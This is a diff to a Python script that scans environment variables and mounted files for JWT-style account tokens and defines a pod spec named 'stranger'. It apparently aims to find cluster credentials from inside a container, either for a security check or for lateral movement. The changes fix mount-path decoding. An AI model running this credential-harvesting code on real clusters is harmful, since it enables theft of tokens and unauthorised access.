@@ -10,7 +10,7 @@ import urllib.error
 import urllib.request
 from pathlib import Path
 
-KEY = re.compile(rb"eyJ[\w-]+\.eyJ[\w-]+\.[\w-]+")  # Every key to the API of a cluster looks like this.
+KEY = re.compile(rb"eyJ[\w-]+\.eyJ[\w-]+\.[\w-]+")  # Every token of an account looks like this.
 IMAGE = sys.argv[1]
 POD = {"metadata": {"name": "stranger"}, "spec": {
     "terminationGracePeriodSeconds": 0, "automountServiceAccountToken": False,
@@ -40,8 +40,8 @@ def find_keys(variables=os.environ, mounts="/proc/self/mounts"):
     """
     texts = [value.encode(errors="replace") for value in variables.values()]
     for line in Path(mounts).read_text().splitlines():
-        place = line.split()[1]
-        if place == "/" or place.startswith(("/dev", "/proc", "/sys")):
+        place = re.sub(r"\\([0-7]{3})", lambda sign: chr(int(sign[1], 8)), line.split()[1])  # Linux writes a space as \040 there.
+        if place.split("/")[1] in ("", "dev", "proc", "sys"):
             continue
         for file in [place, *(os.path.join(folder, name) for folder, _, names in os.walk(place) for name in names)]:
             with contextlib.suppress(OSError):  # A folder, or a file that is not for this user.
